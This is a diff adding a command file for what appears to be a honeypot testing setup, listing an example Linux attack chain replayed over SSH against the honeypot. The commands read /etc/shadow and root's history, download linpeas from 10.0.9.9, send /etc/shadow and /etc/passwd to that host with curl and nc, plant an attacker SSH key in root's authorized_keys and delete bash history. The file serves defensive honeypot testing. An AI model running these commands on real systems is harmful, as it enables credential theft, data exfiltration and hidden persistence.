@@ -1,0 +1,66 @@
+# An example attack chain — the shape an LLM produces for a Linux privesc / exfil exercise.
+# Run it with:
+#   python scripts/63_run_attack_chain.py --commands deploy/demo/attack_chain_example.txt
+#
+# Lines starting with '#' and blank lines are ignored by the runner, so this file can carry
+# its own commentary. Everything else is sent to the honeypot verbatim, over the real SSH
+# transport, from the ParrotOS guest.
+
+# --- 1. who am I, what is this box -----------------------------------------
+id
+whoami
+uname -a
+cat /etc/os-release
+hostname -I
+cat /etc/hostname
+
+# --- 2. situational awareness ----------------------------------------------
+ss -tulpn
+ps aux
+ls -la /home
+ls -la /root
+df -h
+free -h
+
+# --- 3. accounts and privileges --------------------------------------------
+cat /etc/passwd
+grep -v nologin /etc/passwd
+cat /etc/group
+sudo -l
+cat /etc/sudoers
+
+# --- 4. the usual privesc sweep --------------------------------------------
+find / -perm -4000 -type f
+ls -la /etc/cron.d
+cat /etc/crontab
+crontab -l
+ls -la /etc/systemd/system
+
+# --- 5. credential access ---------------------------------------------------
+cat /etc/shadow
+cat /root/.bash_history
+ls -la /root/.ssh
+
+# --- 6. log review ----------------------------------------------------------
+cat /var/log/auth.log
+last
+w
+
+# --- 7. staging and exfiltration -------------------------------------------
+wget http://10.0.9.9/linpeas.sh -O /tmp/linpeas.sh
+chmod +x /tmp/linpeas.sh
+base64 /etc/shadow
+curl -T /etc/shadow http://10.0.9.9/upload
+cat /etc/passwd | nc 10.0.9.9 4444
+
+# --- 8. persistence ---------------------------------------------------------
+echo "ssh-rsa AAAAB3NzaC1yc2E attacker@kali" >> /root/.ssh/authorized_keys
+cat /root/.ssh/authorized_keys
+crontab -e
+systemctl enable backup-agent
+systemctl status backup-agent
+
+# --- 9. cover tracks --------------------------------------------------------
+history
+rm /root/.bash_history
+exit
